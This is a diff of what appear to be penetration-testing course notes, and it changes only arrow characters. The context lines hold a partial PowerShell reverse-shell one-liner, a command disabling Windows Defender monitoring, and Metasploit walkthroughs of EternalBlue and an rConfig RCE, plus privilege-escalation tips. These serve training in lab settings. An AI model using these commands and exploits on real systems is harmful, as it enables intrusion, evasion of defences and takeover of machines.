@@ -48,7 +48,7 @@ powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('10.10.14.
 # If Defender blocks ("malicious content" error), disable real-time monitoring (demo-only / test labs)
 Set-MpPreference -DisableRealtimeMonitoring $true
 ```
-One-liner breakdown (as taught): `New-Object System.Net.Sockets.TCPClient(IP,PORT)` opens the socket → `$stream.Read` loop waits for incoming bytes → ASCII-decodes them → `Invoke-Expression (iex)` runs the received text as a command → result is re-encoded and written back to the stream, with a synthetic `PS <cwd>>` prompt appended each time. This is exactly what the **Nishang** `Invoke-PowerShellTcp` script automates with `-Reverse`/`-Bind` switches.
+One-liner breakdown (as taught): `New-Object System.Net.Sockets.TCPClient(IP,PORT)` opens the socket -> `$stream.Read` loop waits for incoming bytes -> ASCII-decodes them -> `Invoke-Expression (iex)` runs the received text as a command -> result is re-encoded and written back to the stream, with a synthetic `PS <cwd>>` prompt appended each time. This is exactly what the **Nishang** `Invoke-PowerShellTcp` script automates with `-Reverse`/`-Bind` switches.
 
 ### Linux fileless/interpreter-to-shell one-liners
 ```bash
@@ -171,8 +171,8 @@ Questions to answer before choosing an approach: What OS/distro? What shell/prog
 
 ## Exploitation / Technique Walkthrough
 Two fully worked end-to-end examples from the module:
-1. **Windows: EternalBlue (MS17-010)**: `nmap -v -A` reveals Server 2016 w/ SMB open → confirm with `auxiliary/scanner/smb/smb_ms17_010` → `exploit/windows/smb/ms17_010_psexec` with `windows/meterpreter/reverse_tcp` → `getuid` returns `NT AUTHORITY\SYSTEM` → `shell` drops to `cmd.exe`.
-2. **Linux: rConfig 3.9.6 RCE**: `nmap -sC -sV` shows Apache/PHP/CentOS + port 3306 → browser reveals rConfig login with visible version (3.9.6) → search finds `rconfig_vendors_auth_file_upload_rce` → MSF authenticates, uploads a PHP payload, triggers it, deletes it, returns a Meterpreter session running as `apache` → `shell` gives a **non-tty** shell → upgrade with the Python pty one-liner.
+1. **Windows: EternalBlue (MS17-010)**: `nmap -v -A` reveals Server 2016 w/ SMB open -> confirm with `auxiliary/scanner/smb/smb_ms17_010` -> `exploit/windows/smb/ms17_010_psexec` with `windows/meterpreter/reverse_tcp` -> `getuid` returns `NT AUTHORITY\SYSTEM` -> `shell` drops to `cmd.exe`.
+2. **Linux: rConfig 3.9.6 RCE**: `nmap -sC -sV` shows Apache/PHP/CentOS + port 3306 -> browser reveals rConfig login with visible version (3.9.6) -> search finds `rconfig_vendors_auth_file_upload_rce` -> MSF authenticates, uploads a PHP payload, triggers it, deletes it, returns a Meterpreter session running as `apache` -> `shell` gives a **non-tty** shell -> upgrade with the Python pty one-liner.
 
 ## Privilege Escalation Notes
 A shell gained via a web app exploit typically lands you as a low-privilege service account (e.g. `apache`), not an admin/sudo-capable user: `sudo -l` immediately after landing is the natural next step to scope out privesc paths. Shell-escape one-liners (vim/awk/find/perl/ruby/lua) double as classic **GTFOBins-style privesc** techniques when the binary itself is runnable via `sudo`; if `sudo -l` shows one of these allowed, that's a likely instant root path. Full depth covered in **Linux Privilege Escalation** (25) / **Windows Privilege Escalation** (26).
